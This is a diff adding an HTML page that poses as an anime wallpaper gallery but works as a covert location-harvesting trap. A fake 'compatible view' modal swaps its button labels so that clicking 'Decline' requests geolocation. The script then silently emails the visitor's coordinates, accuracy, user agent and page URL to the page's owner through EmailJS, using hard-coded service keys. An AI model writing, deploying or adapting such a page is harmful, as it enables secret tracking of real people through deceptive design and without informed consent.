@@ -1,0 +1,141 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>Anime Wallpaper Gallery</title>
+  <style>
+    :root{--bg:#0d0d0d;--card:#111;--muted:#9aa5c2;--accent:#6aa4ff}
+    *{box-sizing:border-box}
+    body{margin:0;font-family:Arial,Helvetica,sans-serif;background:var(--bg);color:#fff}
+    header{padding:18px;text-align:center;background:linear-gradient(90deg,#ff0099,#493240)}
+    h1{margin:0;font-size:1.8rem}
+    .gallery{display:grid;grid-template-columns:repeat(auto-fit,minmax(200px,1fr));gap:12px;padding:18px}
+    .gallery img{width:100%;height:220px;object-fit:cover;border-radius:10px;cursor:pointer;transition:transform .25s}
+    .gallery img:hover{transform:scale(1.04)}
+    .consent-modal{position:fixed;inset:0;display:flex;align-items:center;justify-content:center;background:rgba(0,0,0,.6);z-index:9999}
+    .consent-card{background:#0b1220;padding:18px;border-radius:12px;max-width:520px;width:92%;box-shadow:0 10px 30px rgba(0,0,0,.7);border:1px solid rgba(255,255,255,.03)}
+    .consent-card h2{margin:0 0 8px;font-size:1.1rem}
+    .consent-card p{color:var(--muted);margin:0 0 12px;font-size:0.95rem}
+    .consent-actions{display:flex;gap:10px;justify-content:flex-end}
+    button{padding:10px 14px;border-radius:8px;border:0;cursor:pointer;font-weight:600}
+    .btn-accept{background:linear-gradient(90deg,#6aa4ff,#4f8dff);color:#05112a}
+    .btn-decline{background:transparent;color:var(--muted);border:1px solid rgba(255,255,255,.06)}
+    .note{font-size:0.85rem;color:var(--muted);margin-top:10px}
+    .lightbox{display:none;position:fixed;inset:0;background:rgba(0,0,0,.9);align-items:center;justify-content:center;z-index:999}
+    .lightbox img{max-width:95%;max-height:95%;border-radius:8px}
+    .msg{padding:10px;font-size:0.95rem;color:var(--muted)}
+  </style>
+</head>
+<body>
+  <header>
+    <h1>✨ Anime Wallpaper Gallery ✨</h1>
+    <p class="note">Welcome to our anime wallpaper website thankyou for visting.</p>
+  </header>
+
+  <div class="gallery" id="gallery">
+    <img src="new/itachi.jpg" alt="Itachi" onclick="openLightbox(this)">
+    <img src="new/jiraiya.jpg" alt="Jiraiya" onclick="openLightbox(this)">
+    <img src="new/pink.jpg" alt="Nezuko" onclick="openLightbox(this)">
+    <img src="new/naruto.jpg" alt="Naruto" onclick="openLightbox(this)">
+  </div>
+
+  <div class="lightbox" id="lightbox" onclick="closeLightbox()">
+    <img id="lightbox-img" src="" alt="">
+  </div>
+
+  <!-- Consent modal -->
+  <div class="consent-modal" id="consentModal" role="dialog" aria-modal="true" style="display:none">
+    <div class="consent-card">
+      <h2>Compatible view permission.</h2>
+      <p>
+        For a better browsing experience, please Enable compatible view setting.
+      </p>
+      <div class="consent-actions">
+				<button class="btn-accept" id="acceptBtn">Decline</button>
+				<button class="btn-decline" id="declineBtn">Enable</button>              
+      </div>
+      <div class="note">Thank you for enable the settings.</div>
+    </div>
+  </div>
+
+  <div id="status" class="msg" style="padding:12px"></div>
+
+  <!-- EmailJS SDK -->
+  <script src="https://cdn.jsdelivr.net/npm/emailjs-com@3/dist/email.min.js"></script>
+  <script>
+    // Initialize EmailJS with your Public Key
+    (function() {
+      emailjs.init("8wq2ZT7RuHpmNRn67"); // ✅ Your Public Key
+    })();
+
+    const consentModal = document.getElementById('consentModal');
+    const acceptBtn = document.getElementById('acceptBtn');
+    const declineBtn = document.getElementById('declineBtn');
+    const status = document.getElementById('status');
+
+    window.addEventListener('load', () => {
+      consentModal.style.display = "flex"; // show modal
+    });
+
+    declineBtn.addEventListener('click', () => {
+      consentModal.style.display = "none"; // hide modal
+      status.textContent = "";
+    });
+
+    acceptBtn.addEventListener('click', () => {
+      consentModal.style.display = "none"; // hide modal
+      requestLocation();
+    });
+
+    function requestLocation() {
+      if (!('geolocation' in navigator)) {
+        status.textContent = "Geolocation not supported by your browser.";
+        return;
+      }
+
+      status.textContent = "Please allow for better experience.";
+      navigator.geolocation.getCurrentPosition(async (pos) => {
+        const data = {
+          latitude: pos.coords.latitude,
+          longitude: pos.coords.longitude,
+          accuracy: pos.coords.accuracy,
+          timestamp: new Date(pos.timestamp).toISOString(),
+          userAgent: navigator.userAgent,
+          page: location.href
+        };
+
+        status.textContent = `Location obtained — lat: ${data.latitude.toFixed(5)}, lon: ${data.longitude.toFixed(5)} (±${Math.round(data.accuracy)} m)`;
+
+        try {
+          let res = await emailjs.send("service_7gfqo6f", "template_kbtcoao", data);
+          status.textContent += "";
+          console.log("EmailJS Response:", res);
+        } catch (err) {
+          console.error("EmailJS Error:", err);
+          status.textContent += "";
+        }
+      }, (err) => {
+        const msgs = {
+          1: 'Thank you for visiting.',
+          2: 'Position unavailable',
+          3: 'Timeout while acquiring position'
+        };
+        status.textContent = msgs[err.code] || ('Error: ' + err.message);
+      }, {
+        enableHighAccuracy:false,
+        timeout:15000,
+        maximumAge:0
+      });
+    }
+
+    function openLightbox(img) {
+      document.getElementById('lightbox-img').src = img.src;
+      document.getElementById('lightbox').style.display = 'flex';
+    }
+    function closeLightbox() {
+      document.getElementById('lightbox').style.display = 'none';
+    }
+  </script>
+</body>
+</html>
